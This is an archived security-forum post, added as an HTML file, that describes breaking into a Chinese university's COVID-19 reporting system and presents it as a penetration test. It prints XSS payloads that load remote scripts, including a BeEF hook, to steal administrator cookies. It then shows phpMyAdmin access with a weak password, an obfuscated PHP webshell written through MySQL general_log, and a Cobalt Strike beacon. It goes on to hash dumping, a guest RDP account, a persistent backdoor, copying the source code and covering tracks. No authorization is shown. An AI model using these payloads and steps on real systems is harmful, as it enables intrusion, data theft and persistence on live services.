@@ -1,0 +1,256 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>某高校疫情系统渗透测试</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>某高校疫情系统渗透测试</h1>
+
+<div class="meta">
+
+作者：loecho
+
+<br>
+
+发布时间：2020-02-27 16:26:12
+
+<br>
+
+浏览：9689
+
+&nbsp;&nbsp;
+
+评论：78
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">某高校疫情系统渗透测试</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-02-27 16:26:12</span>
+<span class="meta_comments"><a href="articles-55139.html#comments">78</a></span>
+                        <span class="meta_author"><a href="members-profile-13438.html" title="loecho" rel="author" class="article-meta-data"><i class="fa fa-user"></i>loecho</a></span>
+                        <span class="meta_eyes">9689</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h2>0x01 信息收集:</h2>
+<p><strong>服务:</strong> 阿里云上</p>
+<p><strong>子域名:</strong> app.xxx.xxx</p>
+<p><strong>框架:</strong> Kohana v2.3.4二次开发(3.2.3之前记得有命令执行)</p>
+<p><strong>阿里云BanIP</strong></p>
+<p><strong>疫情情况微信提交二维码:</strong> </p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/2002271648134807623cb68a92.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/2002271648134807623cb68a92.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>手动随意猜下目录,报错,得到版本号 (Kohana v2.3.4)</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/20022716490e170683f3295b76.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/20022716490e170683f3295b76.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>0x02 手动测试:</h2>
+<p><strong>登录框测试了SQL注入,貌似没有:</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/2002271649207adcc2adec3fe5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/2002271649207adcc2adec3fe5.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>测试XSS看源代码,uesrname:</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/2002271650ce094f3ceccade2c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/2002271650ce094f3ceccade2c.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>测了 usernmae 和 跳转info参数都可控,没有一点处理!</strong></p>
+<h3>构造XSS,闭合标签(输入的用户名,直接保存为Cookies,这程序员有点...):</h3>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/200227165053b0a5bc317c78a7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/200227165053b0a5bc317c78a7.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h3>Payload 构造:</h3>
+<pre><code class="language-javascript">构造闭合标签:
+
+" &gt; &lt;script&gt;alert(document.cookie)&lt;/script&gt; # 最基础XSS
+
+" &gt; &lt;scRipt&gt;srC=//xs.sb/NKQE&gt;&lt;/scRIpT&gt; # 大小写改下,添加链接
+
+" &gt; &lt;/script&gt;&lt;/textarea&gt;&lt;img/src=xyz OnErRor=alert('loecho')&gt; # 通过oneErRor构造!
+
+直接改就可以了,加上js地址!
+
+换个方式(加个换行):
+
+&lt;/tExtArEa&gt; " &gt; &lt;sCRiPt sRC=//xsshs.cn/NKQE&gt;&lt;/sCrIpT&gt;,看解析结果
+
+优化一下:
+
+" &gt; &lt;sCRiPt sRC=//xs.sb/NKQE&gt;&lt;/sCrIpT&gt;
+
+BEeF 平台上一下看看:
+
+[url]http://Mr00t.loehco.me:3000/hook.js[/url] # 源地址
+
+短域名处理:
+
+[url]https://goo.su/0J16[/url]
+
+构造标签:
+
+&lt;/tExtArEa&gt; " &gt; &lt;sCRiPt sRC=//goo.su/0J16&gt;&lt;/sCrIpT&gt;
+
+"&gt; &lt;/script&gt;&lt;/textarea&gt;&lt;img/sRC=//xs.sb/NKQE OnErRor=alert('loecho')&gt;
+</code></pre>
+<p><strong>微信表单,猜测也不用测试了,一样...</strong></p>
+<p><strong>直接平台配置一下XSS,插在表单里:</strong>  </p>
+<p><strong>疫情情况填写严重点….</strong></p>
+<p><strong>容易让管理员看!:</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/200227165164ff80da104eda85.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/200227165164ff80da104eda85.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>收到!Cookies</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/20022717227d93ebb0c52b1e3a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/20022717227d93ebb0c52b1e3a.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>替换直接登录,刚开始以为是用户权限不够,后来收到一堆管理员的Cookies,功能都一样,就一个..</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/20022716510c250eee09bd2dc3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/20022716510c250eee09bd2dc3.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>直接上XSS-BeeF 平台,劫持,都是微信提交表单,应该都可以劫持!</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/20022716520ac753517bb199b4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/20022716520ac753517bb199b4.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>没啥功能没有shell的点,想的构造一个xssFlash更新钓鱼,后来想了想这特殊时期,怂了...</p>
+<h3>看子站把,也是阿里云,登录界面都一样,只是改了改字(这...):</h3>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/2002271652816ba633475a9d5a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/2002271652816ba633475a9d5a.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>因为阿里云没扫目录,就手动测了一下,有PHPINFO,环境是phpstudy阿里云开windows用phpstudy???</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/20022716537a8585a98bfba560.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/20022716537a8585a98bfba560.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>手动测试发现,存在phpmyadmin,上去看了下,试了几个弱口令,狗屎运了 弱口令: 123456,登录查看:</strong></p>
+<p><strong>找到管理员表,这名字,(专家)打扰了..</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/20022716530677fcd9564f2d66.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/20022716530677fcd9564f2d66.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>Cmd5跑一下,得到密码:(这密码!!!这是浪费时间了)</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/2002271654e72d75ff4b529bb7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/2002271654e72d75ff4b529bb7.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>登陆后台,一模一样的东西换汤不换药,还是没有啥功能:</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/20022716548612ed04f69f999e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/20022716548612ed04f69f999e.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>没啥功能点shell,拿phpmyadmin写</strong></p>
+<p><strong>1.看下全局日志,是否开启</strong></p>
+<p><strong>2.开启,设置general_log为on，并且把日志存放路径设置为网站根目录。</strong></p>
+<pre><code>set global general_log = "ON";
+
+SET global general_log_file='C:/phpStudy/WWW/data.php';</code></pre>
+<p><strong>这时候我们查询,就OK了</strong></p>
+<pre><code>select '&lt;?php 
+class UYNF { 
+    function jrVL() {
+        $mtJA = "\x5b" ^ "\x3a";
+        $pWvd = "\xed" ^ "\x9e";
+        $zCMe = "\xd5" ^ "\xa6";
+        $pPhq = "\x18" ^ "\x7d";
+        $JgSX = "\xd6" ^ "\xa4";
+        $xLWN = "\x4f" ^ "\x3b";
+        $DqQl =$mtJA.$pWvd.$zCMe.$pPhq.$JgSX.$xLWN;
+        return $DqQl;
+    }
+    function __destruct(){
+        $esSR=$this-&gt;jrVL();
+        @$esSR($this-&gt;wy);
+    }
+}
+$uynf = new UYNF();
+@$uynf-&gt;wy = isset($_GET['id'])?base64_decode($_POST['loecho']):$_POST['loecho'];
+?&gt;';</code></pre>
+<h2>子站貌似是个疫情知识的微信测试后端:</h2>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/2002271715d13c06dca256a705.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/2002271715d13c06dca256a705.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/200227171615ad535f5fb47f9c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/200227171615ad535f5fb47f9c.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>3.因为目标在阿里云上,直接连肯定封ip,用先知上的一个师傅的方法,用垃圾流量混淆数据包,给蚁剑添加编码器就可以实现:</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/20022716552caa3f368295b215.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/20022716552caa3f368295b215.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>连接看下权限,admin,提权都省了:</strong></p>
+<p></p>
+<h2>0x03 上 CobaltStrike</h2>
+<p><strong>蚁剑终端权限够,移动到System目录下,直接远程上马,Beacon回弹:</strong>
+</p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/20022716564218aed22eb926e2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/20022716564218aed22eb926e2.png" class="size-full visible animated" width="373px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/2002271656601ea1309931066b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/2002271656601ea1309931066b.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>看下进程,杀毒都没有.:</strong>
+</p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/200227165661d0840954260912.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/200227165661d0840954260912.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>dump一下hash</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/2002271657cf32a6f84b6978fa.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/2002271657cf32a6f84b6978fa.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>看下本地还有没有其他Web服务,就这一个:</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2002/2002271724e753ab1e5780184f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2002/2002271724e753ab1e5780184f.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>主机有开3389,写个访客用户,guest,远程连一下</strong></p>
+<p></p>
+<p><strong>穿个免杀处理的后门,扔在自启动文件夹,防止重启后掉了</strong>
+<strong>把源码dump下来,无聊时看看..</strong>
+<strong>阿里云Vps就不横向了,没啥必要了</strong>
+<strong>擦屁股溜了..</strong></p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/34/38_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13438.html"><span>loecho</span></a><span class="posts">7篇文章</span><span class="posts">46篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"><strong>RedTeam@Frashman</strong></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
